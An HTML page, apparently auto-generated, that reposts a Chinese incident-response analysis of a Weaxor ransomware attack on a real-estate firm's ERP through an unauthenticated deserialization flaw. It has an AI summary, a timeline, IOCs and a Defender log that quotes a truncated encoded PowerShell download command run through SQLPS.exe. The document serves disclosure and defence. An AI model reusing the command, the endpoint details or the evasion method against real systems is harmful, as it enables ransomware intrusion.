@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>【勒索预警】警惕！Weax勒索病毒改用国内IP发起0day攻击，某地产ERP遭加密，完整溯源复盘（附IOC） - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>【勒索预警】警惕！Weax勒索病毒改用国内IP发起0day攻击，某地产ERP遭加密，完整溯源复盘（附IOC）</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-10-23
+ · 作者：Solar应急响应团队 · <a href="https://xz.aliyun.com/news/93031" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">WEB安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：主机威胁检测、无文件攻击、LotL攻击、防御规避、恶意进程检测        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">一、攻击事件背景
+本文是Solar应急响应团队对Weaxor勒索家族（Rox、Weax、Roxeaw）利用0day漏洞攻击国内某地产公司ERP系统的完整溯源复盘。公安部网安局在护网专项工作中已点名Sorry、Weax两个勒索家族攻击活跃，制造、商贸、医疗、教育、科技等行业企业接连中招。该家族攻击突破口正从HW期间曝光的1day/Nday漏洞转向真正的0day攻击，漏洞武器化速度显著加快，且结合攻击基建搭建方式判断有AI参与前期攻击基建平台搭建。
+
+二、攻击时间线（2026年8月13日，UTC+8）
+- 16:32:32：攻击者IP 36.137.66.81初次访问9010端口工作流站进行存活试探，被302跳转至登录页；
+- 18:29:49：IP 36.137.66.70首次利用漏洞，调用SQLPS.exe以-nop -w hidden -enc方式拉取加密器，被Windows Defender查杀（Trojan:Win32/Commando.A!ml，运行身份NT AUTHORITY\SYSTEM）；
+- 18:41:52：IP 36.137.66.31第二次利用，再次被Defender查杀；
+- 18:46:00：IP 36.137.66.31第三次利用，创建PowerShell控制台（PID 27824）；
+- 19:03:33：IP 36.137.66.108第四次利用，注入两段ScriptBlock脚本，内存加载远控载荷；
+- 19:04:08：加密器落地C:\Windows\System32\DrUeCKfgv.exe执行，开始加密并批量清除Windows系统日志；
+- 19:08:59：IP 36.134.184.90收尾确认请求，应用已崩溃；
+- 19:12:35：主站返回500，站点彻底崩溃。从初次试探到加密完成全程不到三小时，期间经历两次查杀拦截仍未中断。
+
+三、攻击原理
+漏洞根因是ERP工作流站9010端口 /wf/appservice/BusinessObjectService/GetDictResult 接口的未授权反序列化漏洞：
+1. 路由层面：无扩展名URL由ServiceHandlerFactory接管进入ASP.NET管线，UrlParser正则解析路由；ControllerResolver的ActionIsMatch方法对无[Action]特性的public方法默认放行，反射查找范围覆盖全部public实例与静态方法；
+2. 认证层面：GetDictResult方法体内无CheckLogin()调用，类上无[Authorize]，方法上无[WFVerifyRight]，属认证漏网之鱼，免登录可达；
+3. 反序列化核心：JsonnetDataProvider的DefaultJsonSerializerSettings中TypeNameHandling配置为All，使JSON字典值上的$type字段被服务端解析并实例化为任意类型，攻击者完整控制请求体即可实现任意类型实例化与命令执行；
+4. 防护绕过：WebSecurity的SQL关键字检查仅覆盖.aspx、.ashx、.ajax扩展名，/wf/无扩展名路径不在检查范围内，三层防护全部失效。
+
+四、攻击详情
+1. 防御规避与LotL攻击：攻击者放弃powershell.exe，改用SQL Server自带的SQLPS.exe（同样基于System.Management.Automation引擎，支持-nop -w hidden -enc参数）作为PowerShell备用宿主拉取加密器，规避绝大多数以powershell.exe为目标的进程名告警与命令行审计规则，同时借数据库服务器上&#39;SQL工具运行PowerShell&#39;的表象做环境伪装。Defender最终依靠机器学习模型检出（威胁名带!ml后缀）而非进程名规则命中；
+2. 无文件攻击：第四次利用通过PowerShell ScriptBlock注入两段脚本——第一段为字符串拼接混淆+Base64解码+位移运算的多层混淆加载器，第二段通过GetProcAddress反射调用VirtualAlloc分配内存并执行shellcode，从C2服务器154.213.231.177:10593拉取加密器，全程内存执行；
+3. 痕迹销毁：加密器落地后自19:04:08起批量清除Windows系统日志，破坏现场对抗溯源；
+4. 基础设施：攻击者使用浙江杭州代理池IP段36.137.66.*与36.134.184.*对全网该ERP资产扫描试探（工作流站端口不固定需逐一扫描）；C2位于中国香港（动力线（香港）有限公司），关联未备案域名9v5eqfc.cn及其子域名，注册商为成都垦派科技有限公司，注册邮箱为gmail邮箱；URI后48字节随机数据为Meterpreter stage UUID与RSA公钥哈希，属攻击者基础设施指纹；
+5. 权限上下文：w3wp工作进程为NETWORK SERVICE身份，持有已启用的SeImpersonatePrivilege特权；Defender报告SQLPS运行身份为SYSTEM，与SQL服务账号（NT Service\MSSQLSERVER）矛盾，与&#39;Web层提权后直接执行&#39;路线吻合。
+
+五、攻击特征
+1. 主机威胁检测视角：本文完整展示了基于Windows事件日志、Defender查杀日志、PowerShell ScriptBlock日志、IIS日志（注意UTC与UTC+8时区换算）的交叉印证式主机取证与溯源方法，并强调&#39;告警被拦截不等于攻击被终结&#39;——两次高危查杀记录若被运营人员及时处置，加密大概率可避免；
+2. 恶意进程检测：Defender两次查杀Trojan:Win32/Commando.A!ml，进程级证据（SQLPS.exe SYSTEM身份）与入口级证据（反序列化漏洞）需分开分析，攻击者疑似有意留下SQL程序调用痕迹诱导溯源人员往SQL注入方向排查；
+3. 0day武器化周期极短，从软件公开可获取到漏洞投入实战的周期被大幅压缩，攻击手法与国内红队或专业安全人员高度相似，疑似有AI参与攻击基建搭建；
+4. 事后处置提示：次日管理员远程登录加入denyUrlSequences拒绝序列导致复现404，提醒现场信息同步与配置变更回溯的重要性。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T19:14:26</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">写在前面
+近期，公安部网安局在护网专项工作中发布提醒文章，文中明确点名Sorry、Weax两个勒索家族近期攻击十分活跃，制造、商贸、医疗、教育、科技等行业的企业接连中招。作为长期奋战在一线的应急响应团队，我们对这个提醒的感受比大多数人都要直接，因为我们就身处这些案例的现场。
+Solar应急响应团队一直在持续跟进Weaxor勒索家族（Rox、Weax、Roxeaw）的攻击事件。六月底，我们发布了Weaxor与TellYouThePass两大家族借管家婆软件攻击国内中小企业的全链路复盘。通过近几个月的分析，可以观察到该家族的明显变化，其突破口正在从HW期间曝光的1day、Nday漏洞转向真正的0day攻击，且漏洞武器化的速度显著加快，从软件公开可获取到漏洞投入实战的周期被压缩得极短。结合攻击基建的搭建方式与作案流程的熟练程度，基本可以确定有AI参与了前期攻击基建平台的搭建，其攻击手法与国内红队或专业安全人员高度相似。
+solar平台Weaxor勒索家族特征查询，标注家族名称、加密后缀、勒索信样式等关键字段
+截至目前，我们已经处置了多起0day攻击导致的勒索事件，相关案例的全流程复盘会在本账号陆续更新，感兴趣的读者可以点个关注，第一时间获取后续内容。
+阅读说明
+按照惯例，本文对受害企业名称、受害资产地址及ERP厂商名称做脱敏处理，涉及厂商标识的文件路径与命名空间已做部分遮蔽，配图中的敏感信息也已打码。下文将完整展示本次事件的溯源路径、代码审计过程与攻击闭环。需要提前说明的是，真实的溯源过程远没有文章呈现的这样顺利，我们在文末整理了处置过程中遇到的几个问题，供同行参考。
+相关ERP在资产测绘平台通过指纹统计数量
+一、攻击时间线还原
+1.1 时区换算说明
+被攻击的WEB应用日志使用UTC时区，Windows系统日志使用UTC+8本地时间。下文凡涉及WEB日志与系统日志对照之处，均按&#34;WEB日志UTC时间加8小时等于本地时间&#34;进行换算。以受害主站为例，页面时间与服务器本地时间相差8小时。
+受害主站页面与服务器本地时间对照，WEB应用时区为UTC，与系统本地时间（UTC+8）相差8小时
+1.2 初次存活试探（16:32:32，36.137.66.81）
+2026年8月13日 16:32:32（本地时间，对应WEB日志UTC时间08:32:32），攻击者IP 36.137.66.81初次访问受害服务器9010端口工作流站进行存活试探。由于该ERP的认证机制，未登录请求被自动302跳转至9000端口主站登录页。
+9010工作流站WEB访问日志，36.137.66.81初次访问，返回302跳转
+威胁情报平台查询结果，36.137.66.81（中国 浙江杭州）
+1.3 首次漏洞利用，SQLPS.exe拉取加密器被Defender拦截（18:29:49，36.137.66.70）
+2026年8月13日 18:29:49（本地时间，对应WEB日志UTC时间10:29:49），攻击者IP 36.137.66.70以POST方式请求 /wf/appservice/BusinessObjectService/GetDictResult，响应时延2.78秒，明显长于正常业务请求，符合命令执行类载荷的响应特征。
+9010工作流站WEB访问日志，36.137.66.70 POST GetDictResult，时延2.78秒
+威胁情报平台查询结果，36.137.66.70（中国 浙江杭州）
+与本次请求相对应，系统日志显示Windows Defender于2026年8月13日 18:29:48拦截并查杀了攻击者发起的恶意命令。攻击者调用 C:\Program Files (x86)\Microsoft SQL Server\150\Tools\Binn\SQLPS.exe，以 -nop -w hidden -enc 方式运行加密命令，从远程服务器拉取加密器。Defender将其识别为 Trojan:Win32/Commando.A!ml，查杀时进程运行身份为 NT AUTHORITY\SYSTEM。
+相关特征（Defender查杀日志原文，加密命令行过长，此处截断）：
+Microsoft Defender 防病毒 检测到恶意软件或其他可能不需要的软件。
+         名称: Trojan:Win32/Commando.A!ml
+         ID: 2147840094
+         严重性: 严重
+         类别: 特洛伊木马
+         路径: CmdLine:_C:\Program Files (x86)\Microsoft SQL Server\150\Tools\Binn\SQLPS.exe -nop -w hidden -enc RgB1AE4AYwB0AEkAbwBOACAAcQBIAHoAKAAkAHsAVQBoAH0ALAAkAHsARQBYAH0AKQB7AEYAbwBSACgAJABOAD0AMAA7ACQATgAgAC0AbAB0ACAAJAB7AFUAaAB9AC4AYwBvAHUATgB0ADsAJABOACsAKwApAHsAJAB7AFUAaAB9AFsAJABOAF0APQAoACQAewBVAGgAfQBbACQATgBdAC0AYgBYAG8AUgAkAHsARQBYAH0AKQB9AFIARQB0AHUAUgBOACAAWwBzAFkAcwB0AEUATQAuAHQARQBYAHQALgBFAE4AYwBvAGQASQBOAGcAXQA6ADoAYQBzAGMASQBJAC4AZwBFAHQAcwB0AFIASQBOAGcAKAAkAHsAVQBoAH0AKQB9ADsAJAB7AFoAUwBXAFAAfQA9ACgAJgBxAEgAegAoAFsAcwBZAHMAdABFAE0ALgBiAFkAdABFAFsAXQBdAEAAKAAwAHgANgAyACwAMAB4ADYARQAsADAAeAA3ADMALAAwAHgAQgAsADAAeAAzACwAMAAwAHgAMwA...（后略）
+         用户: NT AUTHORITY\SYSTEM
+Windows Defender查杀事件详情（2026年8月13日 18:29:48，Trojan:Win32/Commando.A!ml，用户NT AUTHORITY\SYSTEM）
+1.4 第二次漏洞利用，再次调用SQLPS.exe（18:41:52，36.137.66.31）
+2026年8月13日 18:41:52（本地时间，对应WEB日志UTC时间10:41:52），攻击者IP 36.137.66.31再次以POST方式请求GetDictResult接口，时延0.534秒。
+9010工作流站WEB访问日志，36.137.66.31 POST GetDictResult，时延0.534秒
+威胁情报平台查询结果，36.137.66.31（中国 浙江杭州）
+与本次请求相对应，系统日志显示Windows Defender于18:41:52再次查杀同类恶意命令，威胁名称、查杀特征与第一次完全一致。
+Windows 
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
